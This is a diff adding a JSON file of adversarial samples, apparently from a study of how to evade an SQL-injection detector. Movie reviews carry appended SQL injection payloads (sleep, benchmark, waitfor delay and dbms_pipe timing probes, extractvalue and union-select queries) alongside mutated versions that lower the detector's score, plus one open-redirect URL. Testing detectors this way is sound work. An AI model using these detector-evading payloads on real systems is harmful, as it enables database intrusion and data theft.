@@ -1,0 +1,352 @@
+{
+  "suite": "author_reference",
+  "samples": [
+    {
+      "source": 36037,
+      "payload": "I actually flipped to Lifetime channel by mistake, just as this movie was beginning, AND ended-up watching it. <br /><br />It certainly deals with a serious issue, probably more prevalent than we realize, in terms of this type of attack of a young woman by an ego-maniacal fellow-student, who feels he's above the system, AND, unfortunately, often is.<br /><br />The cast here was believable, AND the performances credible. A lot of these Canadian/Lifetime flicks are decidedly \"over-the-top.\" However, this is one I might label as \"under-the-top.\"<br /><br />While appreciating the fact that it wasn't presented in an overblown fashion, this film somehow seemed=a record being played at a slower speed than proper, the 96 minutes seemed=many more, AND it had the effect of looking=a shorter film, looped over-and-over, seemingly going on AND on AND on AND ON - before reaching its inevitable AND predictable conclusion.<br\"UE1",
+      "original": "I actually flipped to Lifetime channel by mistake, just as this movie was beginning, and ended-up watching it. <br /><br />It certainly deals with a serious issue, probably more prevalent than we realize, in terms of this type of attack of a young woman by an ego-maniacal fellow-student, who feels he's above the system, and, unfortunately, often is.<br /><br />The cast here was believable, and the performances credible. A lot of these Canadian/Lifetime flicks are decidedly \"over-the-top.\" However, this is one I might label as \"under-the-top.\"<br /><br />While appreciating the fact that it wasn't presented in an overblown fashion, this film somehow seemed like a record being played at a slower speed than proper, the 96 minutes seemed like many more, and it had the effect of looking like a shorter film, looped over-and-over, seemingly going on and on and on and ON - before reaching its inevitable and predictable conclusion.<br\"UE1",
+      "label": 1,
+      "attempts": 1,
+      "mutations": 8,
+      "operators": [
+        "remove_comments_2a",
+        "remove_comments",
+        "skip",
+        "remove_comments_2b",
+        "hex2decimal",
+        "DML_substitution",
+        "DML_substitution",
+        "toggle_case"
+      ],
+      "score_before": 0.5003829002380371,
+      "score_after": 0.30176377296447754
+    },
+    {
+      "source": 30371,
+      "payload": "This film is fantastic as it explores storytelling AND fantasy in the way a child would, for adults. The idea of a child's drawings becoming a place she can physically visit AND have influence over is wonderful. At the same time you could get all child psychologist about it AND say she's really exploring her subconscious, just as we all do in our dreams when we sleep. The bit that gives me goose-pimples is when her Dad is in the paper house, AND chases her. The only thing I can't stand is that'1\" )  r=( SELECT * from  ( SELECT ( sleep ( 5  )  )   ) sgvo )  AND  ( \"fkmh\" = \"fkmh",
+      "original": "This film is fantastic as it explores storytelling and fantasy in the way a child would, for adults. The idea of a child's drawings becoming a place she can physically visit and have influence over is wonderful. At the same time you could get all child psychologist about it and say she's really exploring her subconscious, just as we all do in our dreams when we sleep. The bit that gives me goose-pimples is when her Dad is in the paper house, and chases her. The only thing I can't stand is that'1\" )  rlike  ( select * from  ( select ( sleep ( 5  )  )   ) sgvo )  and  ( \"fkmh\" = \"fkmh",
+      "label": 1,
+      "attempts": 1,
+      "mutations": 3,
+      "operators": [
+        "remove_comments_2b",
+        "DML_substitution",
+        "toggle_case"
+      ],
+      "score_before": 0.5025845170021057,
+      "score_after": 0.3042111396789551
+    },
+    {
+      "source": 3610,
+      "payload": "Id just like to say that the film was good AND touching. The film explains to you the real meaning of being saved OR born again AND is very well set out. The acting was quite good but could do with some improvements. The story Board is catchy AND when my church had youth service AND we watched it,8 people gave there life to Christ. Id just like to say too anyone who is reading this, give your life to Christ AND repent from your sin. PLease visit www.lifeofacristian.piczo.com Thank you Andrew<br /><br />The word of God will not turn Void. So Get saved AND repent from your sin!\"1\" )  AND 3824 = benchmark ( 5000000,md5 ( 0x76555642  )  )   AND  ( \"jozh\" = \"jozh",
+      "original": "Id just like to say that the film was good and touching. The film explains to you the real meaning of being saved or born again and is very well set out. The acting was quite good but could do with some improvements. The story Board is catchy and when my church had youth service and we watched it,8 people gave there life to Christ. Id just like to say too anyone who is reading this, give your life to Christ and repent from your sin. PLease visit www.lifeofacristian.piczo.com Thank you Andrew<br /><br />The word of God will not turn Void. So Get saved and repent from your sin!\"1\" )  and 3824 = benchmark ( 5000000,md5 ( 0x76555642  )  )   and  ( \"jozh\" = \"jozh",
+      "label": 1,
+      "attempts": 1,
+      "mutations": 1,
+      "operators": [
+        "toggle_case"
+      ],
+      "score_before": 0.5041216611862183,
+      "score_after": 0.25596240162849426
+    },
+    {
+      "source": 470,
+      "payload": "This murder mystery with musical numbers is long on atmosphere AND character but rather short on suspense AND plausibility. Based on a stage play by Broadway showman Earl Carroll AND others, it com' ( SELECT * from ( SELECT ( sleep ( 5 ) ) ) srmq ) AND ( ( ( \"%\" = \"",
+      "original": "This murder mystery with musical numbers is long on atmosphere and character but rather short on suspense and plausibility. Based on a stage play by Broadway showman Earl Carroll and others, it com' ( select * from  ( select ( sleep ( 5  )  )   ) srmq )  and   (  (   ( \"%\" = \"",
+      "label": 1,
+      "attempts": 2,
+      "mutations": 8,
+      "operators": [
+        "remove_comments_3",
+        "remove_comments",
+        "DML_substitution",
+        "DML_substitution",
+        "DML_substitution",
+        "convert_harmless_subquery_to_true",
+        "simplify_logical_expressions",
+        "toggle_case"
+      ],
+      "score_before": 0.5047988295555115,
+      "score_after": 0.28307920694351196
+    },
+    {
+      "source": 13016,
+      "payload": "Watching this again recently, I found it heartwarming to see the way they sincerely tried to bring the book to the screen, even if the shoestring budget AND hammy actors meant inevitable failure. By \"1\" OR 8315 =  ( SELECT count ( * )  from sysibm.systables as t1,sysibm.systables as t2,sysibm.systables as t3 )  AND \"xqgt\"=\"xqgt",
+      "original": "Watching this again recently, I found it heartwarming to see the way they sincerely tried to bring the book to the screen, even if the shoestring budget and hammy actors meant inevitable failure. By \"1\" or 8315 =  ( select count ( * )  from sysibm.systables as t1,sysibm.systables as t2,sysibm.systables as t3 )  and \"xqgt\" like \"xqgt",
+      "label": 1,
+      "attempts": 1,
+      "mutations": 10,
+      "operators": [
+        "placeholders_replace",
+        "hex2decimal",
+        "DML_substitution",
+        "remove_comments_2a",
+        "remove_comments_2b",
+        "placeholders_replace",
+        "DML_substitution",
+        "hex2decimal",
+        "decode_url_encoding",
+        "toggle_case"
+      ],
+      "score_before": 0.5156522989273071,
+      "score_after": 0.30460691452026367
+    },
+    {
+      "source": 20902,
+      "payload": "I love the Satan Pit!!! David Tennant is such a great actor AND so is Billie Piper!!! Who else loves Will Thorp to pieces??? He is so cute, isn't he? I hated the bits where he got possessed by the devil AND where he got told to \"go to hell\", as Rose so bluntly put it. Mind you, he was quite funny when he 'hi' )  OR  ( 'a' = 'a",
+      "original": "I love the Satan Pit!!! David Tennant is such a great actor and so is Billie Piper!!! Who else loves Will Thorp to pieces??? He is so cute, isn't he? I hated the bits where he got possessed by the devil and where he got told to \"go to hell\", as Rose so bluntly put it. Mind you, he was quite funny when he 'hi' )  or  ( 'a' = 'a",
+      "label": 1,
+      "attempts": 3,
+      "mutations": 3,
+      "operators": [
+        "hex2decimal",
+        "convert_harmless_subquery_to_true",
+        "toggle_case"
+      ],
+      "score_before": 0.5199699997901917,
+      "score_after": 0.4161960482597351
+    },
+    {
+      "source": 1854,
+      "payload": "Other commenters have described this movie as \"classic 1950s SciFi\" with clever use of stock footage AND documentary footage, AND clever character interaction.<br /><br />Nothing could be further from the truth.<br /><br />Yes, this is classic 1950s SciFi...but 1950s SciFi at its most blindingly stupid worst.<br /><br />Consider that the Mantis's first prey is a radar station shown first from the air, then on the ground... but the station is (from the air) pictured as on a mountaintop, with snow on one side AND semi-cleared dark ground on the other side, but when (on the ground) investigato\"1'OR ( SELECT 'ydvg' from dual where 7108 = 7108",
+      "original": "Other commenters have described this movie as \"classic 1950s SciFi\" with clever use of stock footage and documentary footage, and clever character interaction.<br /><br />Nothing could be further from the truth.<br /><br />Yes, this is classic 1950s SciFi...but 1950s SciFi at its most blindingly stupid worst.<br /><br />Consider that the Mantis's first prey is a radar station shown first from the air, then on the ground... but the station is (from the air) pictured as on a mountaintop, with snow on one side and semi-cleared dark ground on the other side, but when (on the ground) investigato\"1'|| ( select 'ydvg' from dual where 7108 = 7108",
+      "label": 1,
+      "attempts": 1,
+      "mutations": 2,
+      "operators": [
+        "DML_substitution",
+        "toggle_case"
+      ],
+      "score_before": 0.5286457538604736,
+      "score_after": 0.42737168073654175
+    },
+    {
+      "source": 5461,
+      "payload": "Rififi deservedly gets a lot of mention for the famous heist scene, AND, indeed, that scene deserves all the credit it gets. It's a masterful piece of suspense, character interaction AND photography. But Rififi isn't just this one scene'1' )  AND extractvalue ( 7982,concat ( 0x5c,0x7171706a71, ( SELECT  ( elt ( 7982 = 7982,1  )  )   ) ,0x717a767a71  )  )   AND  ( 'pmzp' like 'pmzp",
+      "original": "Rififi deservedly gets a lot of mention for the famous heist scene, and, indeed, that scene deserves all the credit it gets. It's a masterful piece of suspense, character interaction and photography. But Rififi isn't just this one scene'1' )  and extractvalue ( 7982,concat ( 0x5c,0x7171706a71, ( select  ( elt ( 7982 = 7982,1  )  )   ) ,0x717a767a71  )  )   and  ( 'pmzp' like 'pmzp",
+      "label": 1,
+      "attempts": 1,
+      "mutations": 7,
+      "operators": [
+        "placeholders_replace",
+        "remove_comments_2a",
+        "remove_comments_2a",
+        "remove_comments_3",
+        "decode_url_encoding",
+        "remove_comments_2b",
+        "toggle_case"
+      ],
+      "score_before": 0.5307937264442444,
+      "score_after": 0.274928480386734
+    },
+    {
+      "source": 37053,
+      "payload": "All in all, an excellent movie from that time AND source (coming from Warner Brothers as it was peaking in craftsmanship AND style just before WWII), provided you don't take it at all seriously. The movie really makes no claim to being historically accurate, AND is certainly no more OR less accurate OR believable than say, JFK. (This one may actually be more honest abo\"1'|| ( SELECT 'ersu' where 4123 = 4123 AND 8312 = dbms_pipe.receive_message ( chr ( 69 ) ||chr ( 79 ) ||chr ( 101 ) ||chr ( 68 ) ,5 ) --",
+      "original": "All in all, an excellent movie from that time and source (coming from Warner Brothers as it was peaking in craftsmanship and style just before WWII), provided you don't take it at all seriously. The movie really makes no claim to being historically accurate, and is certainly no more or less accurate or believable than say, JFK. (This one may actually be more honest abo\"1'|| ( select 'ersu' where 4123 = 4123 and 8312 = dbms_pipe.receive_message ( chr ( 69 ) ||chr ( 79 ) ||chr ( 101 ) ||chr ( 68 ) ,5 ) --",
+      "label": 1,
+      "attempts": 2,
+      "mutations": 4,
+      "operators": [
+        "hex2decimal",
+        "remove_comments_2a",
+        "remove_comments",
+        "toggle_case"
+      ],
+      "score_before": 0.5493563413619995,
+      "score_after": 0.428238183259964
+    },
+    {
+      "source": 14671,
+      "payload": "This is one of those films you can have on for a couple of hours on a Sunday morning -- able to do other things with no real complications in losing any understanding of the proceedings, AND gaining some fascination in wondering why such mediocrities acquired the manpower AND financial resources to be produced in the first place.<br /><br />Of course, with all the cable channels, as well as Lifetime's need to fill its time slots with 100 OR so hours worth of movies per we\"1%\"  )  )   OR 7552 =  ( SELECT count ( * )  from rdb$fields as t1,rdb$types as t2,rdb$collations as t3,rdb$functions as t4 )  AND   (  (  \"%\" = \"",
+      "original": "This is one of those films you can have on for a couple of hours on a Sunday morning -- able to do other things with no real complications in losing any understanding of the proceedings, and gaining some fascination in wondering why such mediocrities acquired the manpower and financial resources to be produced in the first place.<br /><br />Of course, with all the cable channels, as well as Lifetime's need to fill its time slots with 100 or so hours worth of movies per we\"1%\"  )  )   or 7552 =  ( select count ( * )  from rdb$fields as t1,rdb$types as t2,rdb$collations as t3,rdb$functions as t4 )  and   (  (  \"%\" = \"",
+      "label": 1,
+      "attempts": 1,
+      "mutations": 2,
+      "operators": [
+        "hex2decimal",
+        "toggle_case"
+      ],
+      "score_before": 0.5515075922012329,
+      "score_after": 0.2997288107872009
+    },
+    {
+      "source": 31451,
+      "payload": "I watched this movie for the first time a few weeks ago, AND It was quite possibly one of the most boring, unfunny films I ever had the misfortune of seeing. First of all Matthew Modine is a terrible actor, AND ruined most of the movie, on top of that, the plot is just way too silly. The only reason a checked into this film was because of Alec Baldwin, AND his character was eliminated pretty quickly. Unless you are a fan of Michelle Phiffer you should probably avoid this movie like the plague. Many people can't praise this film enough, but I just cannot figure out what people find so terrific about it. If its supposed to be the black humor that makes this film so terrific, then I guess anything can pass for comedy these days.\" ) ;waitfor delay '0:0:__TIME__'--",
+      "original": "I watched this movie for the first time a few weeks ago, and It was quite possibly one of the most boring, unfunny films I ever had the misfortune of seeing. First of all Matthew Modine is a terrible actor, and ruined most of the movie, on top of that, the plot is just way too silly. The only reason a checked into this film was because of Alec Baldwin, and his character was eliminated pretty quickly. Unless you are a fan of Michelle Phiffer you should probably avoid this movie like the plague. Many people can't praise this film enough, but I just cannot figure out what people find so terrific about it. If its supposed to be the black humor that makes this film so terrific, then I guess anything can pass for comedy these days.\" ) ;waitfor delay '0:0:__TIME__'--",
+      "label": 1,
+      "attempts": 2,
+      "mutations": 5,
+      "operators": [
+        "replace_equals_to_true",
+        "replace_equals_to_true",
+        "remove_comments_2a",
+        "simplify_logical_expressions",
+        "toggle_case"
+      ],
+      "score_before": 0.5529274940490723,
+      "score_after": 0.4345051646232605
+    },
+    {
+      "source": 17835,
+      "payload": "This film was really a breath of fresh air from the load of Hollywood crap I've seen recently. The acting is superb AND the characters are engaging AND oddly endearing. There really isn't much to the story, it's simple AND it works well. An easy film to just sit down AND enjoy. The mood was fantastic AND the sets really helped push the movie along AND offered some nice visuals. The film obviously has aspects of horror, yet is geared a little more towards the humorous side of things. You won't be laughing out loud hysterically with this one, but you'll be smiling the whole way through. The humor works very well with the characters AND the superb acting doesn't hurt. I really watched this movie based on the fact that Ron Perlman was in it. His ro\"select  ( case when  ( 6615 = 3564 )  then 1 else 6615* ( SELECT 6615 from master..sysdatabases )  end ) --",
+      "original": "This film was really a breath of fresh air from the load of Hollywood crap I've seen recently. The acting is superb and the characters are engaging and oddly endearing. There really isn't much to the story, it's simple and it works well. An easy film to just sit down and enjoy. The mood was fantastic and the sets really helped push the movie along and offered some nice visuals. The film obviously has aspects of horror, yet is geared a little more towards the humorous side of things. You won't be laughing out loud hysterically with this one, but you'll be smiling the whole way through. The humor works very well with the characters and the superb acting doesn't hurt. I really watched this movie based on the fact that Ron Perlman was in it. His ro\"select  ( case when  ( 6615 = 3564 )  then 1 else 6615* ( select 6615 from master..sysdatabases )  end ) --",
+      "label": 1,
+      "attempts": 3,
+      "mutations": 4,
+      "operators": [
+        "remove_comments",
+        "placeholders_replace",
+        "replace_equals_to_true",
+        "toggle_case"
+      ],
+      "score_before": 0.5769175291061401,
+      "score_after": 0.3871053159236908
+    },
+    {
+      "source": 37411,
+      "payload": "I cannot see why filmmakers remade this movie. <br /><br />The 1972 movie with McQueen AND McGraw is almost a classic. Steve McQueen was an outstanding actor AND Baldwin is only an inadequate actor. He has no passion in his play.Also the action in the original \"Getaway\" was fantastic. But the remake has ' SELECT sleep ( 5 )  AND   (  (   ( \"zlal\" = \"zlal",
+      "original": "I cannot see why filmmakers remade this movie. <br /><br />The 1972 movie with McQueen and McGraw is almost a classic. Steve McQueen was an outstanding actor and Baldwin is only an inadequate actor. He has no passion in his play.Also the action in the original \"Getaway\" was fantastic. But the remake has ' select sleep ( 5 )  and   (  (   ( \"zlal\" = \"zlal",
+      "label": 1,
+      "attempts": 1,
+      "mutations": 10,
+      "operators": [
+        "DML_substitution",
+        "decode_url_encoding",
+        "replace_equals_to_true",
+        "skip",
+        "skip",
+        "DML_substitution",
+        "hex2decimal",
+        "DML_substitution",
+        "remove_comments_3",
+        "toggle_case"
+      ],
+      "score_before": 0.5842481255531311,
+      "score_after": 0.4365967810153961
+    },
+    {
+      "source": 34206,
+      "payload": "The prior comments are way to generous. This movie is a waste of electricity AND plastic. On the other hand, I have had a great deal of fun giving it to friends to watch AND describing it beforehand as \"beyond belief!\" \"no words can express how I feel about this\" \"This movie will move you\" As expected, the friends took these nondescript comments as enthusiastic endorsements. They were wrong. The sadistic pleasure I had foisting this on people was well worth the $'-1385'  )  )   )  OR 5903 =  ( 'qqpjq'OR ( SELECT case 5903 when 5903 then 1 else 0 end from rdb$database ) OR'qzvzq' )  AND   (  (   ( 'mjjd' = 'mjjd",
+      "original": "The prior comments are way to generous. This movie is a waste of electricity and plastic. On the other hand, I have had a great deal of fun giving it to friends to watch and describing it beforehand as \"beyond belief!\" \"no words can express how I feel about this\" \"This movie will move you\" As expected, the friends took these nondescript comments as enthusiastic endorsements. They were wrong. The sadistic pleasure I had foisting this on people was well worth the $'-1385'  )  )   )  or 5903 =  ( 'qqpjq'|| ( select case 5903 when 5903 then 1 else 0 end from rdb$database ) ||'qzvzq' )  and   (  (   ( 'mjjd' = 'mjjd",
+      "label": 1,
+      "attempts": 1,
+      "mutations": 5,
+      "operators": [
+        "convert_harmless_subquery_to_true",
+        "replace_equals_to_true",
+        "DML_substitution",
+        "remove_comments_2b",
+        "toggle_case"
+      ],
+      "score_before": 0.6083868145942688,
+      "score_after": 0.401750773191452
+    },
+    {
+      "source": 27568,
+      "payload": "Well I'm probably about to be lambasted by everyone on this site, but The Good Earth is one of the worst structured films I've seen in a long time. We have a 2 AND a half hour film that feels=its three AND a half because it has two films in one. The first film tells the story of a family that has to move form their home because of drought AND famine. They have to travel south to the cities to find food OR work of some kind. Conveniently they happen to find a bag of jewels AND at the same time they find out that the drought has ended. Yeah OK. With this knowledge they return home with their riches AND everything is fine AND wonderful again. <br /><br />Well that takes about an hour AND a half of film AND while its incredibly lifeless at \" SELECT * from users where id = 1 true = 1 -- 1",
+      "original": "Well I'm probably about to be lambasted by everyone on this site, but The Good Earth is one of the worst structured films I've seen in a long time. We have a 2 and a half hour film that feels like its three and a half because it has two films in one. The first film tells the story of a family that has to move form their home because of drought and famine. They have to travel south to the cities to find food or work of some kind. Conveniently they happen to find a bag of jewels and at the same time they find out that the drought has ended. Yeah OK. With this knowledge they return home with their riches and everything is fine and wonderful again. <br /><br />Well that takes about an hour and a half of film and while its incredibly lifeless at \" select * from users where id = 1 <@$ or 1 = 1 -- 1",
+      "label": 1,
+      "attempts": 2,
+      "mutations": 4,
+      "operators": [
+        "simplify_logical_expressions",
+        "DML_substitution",
+        "remove_comments",
+        "toggle_case"
+      ],
+      "score_before": 0.6111404299736023,
+      "score_after": 0.4825562834739685
+    },
+    {
+      "source": 27943,
+      "payload": "But it's not. The plot isn't all that bad, the actors aren't all terrible so it should be decent. Instead though despite a good starting point the plot just drags on AND suffers from a lot of those \"I can'\"1'+ ( SELECT 'dpun' where 4760 = 4760",
+      "original": "But it's not. The plot isn't all that bad, the actors aren't all terrible so it should be decent. Instead though despite a good starting point the plot just drags on and suffers from a lot of those \"I can'\"1'+ ( select 'dpun' where 4760 = 4760",
+      "label": 1,
+      "attempts": 1,
+      "mutations": 10,
+      "operators": [
+        "placeholders_replace",
+        "convert_harmless_subquery_to_true",
+        "hex2decimal",
+        "remove_comments",
+        "hex2decimal",
+        "DML_substitution",
+        "remove_comments_2a",
+        "convert_harmless_subquery_to_true",
+        "hex2decimal",
+        "toggle_case"
+      ],
+      "score_before": 0.6133660078048706,
+      "score_after": 0.4133893549442291
+    },
+    {
+      "source": 9436,
+      "payload": "It is hard to describe this film AND one wants to tried hard not to dismiss it too quickly because you have a feeling that this might just be the perfect film for some 12 years old girl...<br /><br />This film has a nice concept-the modern version of Sleeping Beauty with a twist. It has some rather dreamy shots AND some nice sketches of the young boy relationship with his single working mother AND his schoolmate... a nice start you might say, but then it got a bit greedy, very greedy, it tries to be a science fiction, a drama, a thriller, a possible romantic love st'1\" ) ) UNION all SELECT null,null,null#",
+      "original": "It is hard to describe this film and one wants to tried hard not to dismiss it too quickly because you have a feeling that this might just be the perfect film for some 12 years old girl...<br /><br />This film has a nice concept-the modern version of Sleeping Beauty with a twist. It has some rather dreamy shots and some nice sketches of the young boy relationship with his single working mother and his schoolmate... a nice start you might say, but then it got a bit greedy, very greedy, it tries to be a science fiction, a drama, a thriller, a possible romantic love st'1\"  )  )   union all select null,null,null#",
+      "label": 1,
+      "attempts": 1,
+      "mutations": 8,
+      "operators": [
+        "remove_comments_3",
+        "placeholders_replace",
+        "simplify_logical_expressions",
+        "placeholders_replace",
+        "decode_url_encoding",
+        "remove_comments_2a",
+        "replace_equals_to_true",
+        "toggle_case"
+      ],
+      "score_before": 0.6837929487228394,
+      "score_after": 0.42029839754104614
+    },
+    {
+      "source": 38829,
+      "payload": "There are so many holes in the plot, it makes you wonder if they knew they had an audience for this AND just threw it together. I don't know much about George Zucco, but I've seen him in two movies.\"-4635\" UNION all SELECT 5087,5087,5087,5087,5087,5087,5087,5087,5087,5087#",
+      "original": "There are so many holes in the plot, it makes you wonder if they knew they had an audience for this and just threw it together. I don't know much about George Zucco, but I've seen him in two movies.\"-4635\" union all select 5087,5087,5087,5087,5087,5087,5087,5087,5087,5087#",
+      "label": 1,
+      "attempts": 1,
+      "mutations": 7,
+      "operators": [
+        "hex2decimal",
+        "skip",
+        "hex2decimal",
+        "DML_substitution",
+        "convert_harmless_subquery_to_true",
+        "hex2decimal",
+        "toggle_case"
+      ],
+      "score_before": 0.6958088874816895,
+      "score_after": 0.46154797077178955
+    },
+    {
+      "source": 30044,
+      "payload": "The storyplot was okay by itself, but the film felt very bubbly AND fake. It also had the worst ending. They were probably going for a surprise ending, but all it did was leave me the question of what the whole point of the story was. All other teen movies are better than this one.'select  ( case when  ( 4059 = 7807 )  then 4059 else 1/ ( SELECT 0 )  end ) --",
+      "original": "The storyplot was okay by itself, but the film felt very bubbly and fake. It also had the worst ending. They were probably going for a surprise ending, but all it did was leave me the question of what the whole point of the story was. All other teen movies are better than this one.'select  ( case when  ( 4059 = 7807 )  then 4059 else 1/ ( select 0 )  end ) --",
+      "label": 1,
+      "attempts": 3,
+      "mutations": 2,
+      "operators": [
+        "hex2decimal",
+        "toggle_case"
+      ],
+      "score_before": 0.7177748680114746,
+      "score_after": 0.48138195276260376
+    },
+    {
+      "source": 3311,
+      "payload": "wp-login.php?redirect_to=http://www.lawqt.com/5029.html",
+      "original": "wp-login.php?redirect_to=http%3A%2F%2Fwww.lawqt.com%2F5029.html",
+      "label": 1,
+      "attempts": 1,
+      "mutations": 4,
+      "operators": [
+        "replace_equals_to_true",
+        "remove_comments_2a",
+        "remove_comments_2b",
+        "decode_url_encoding"
+      ],
+      "score_before": 0.7702659964561462,
+      "score_after": 0.42396292090415955
+    }
+  ]
+}
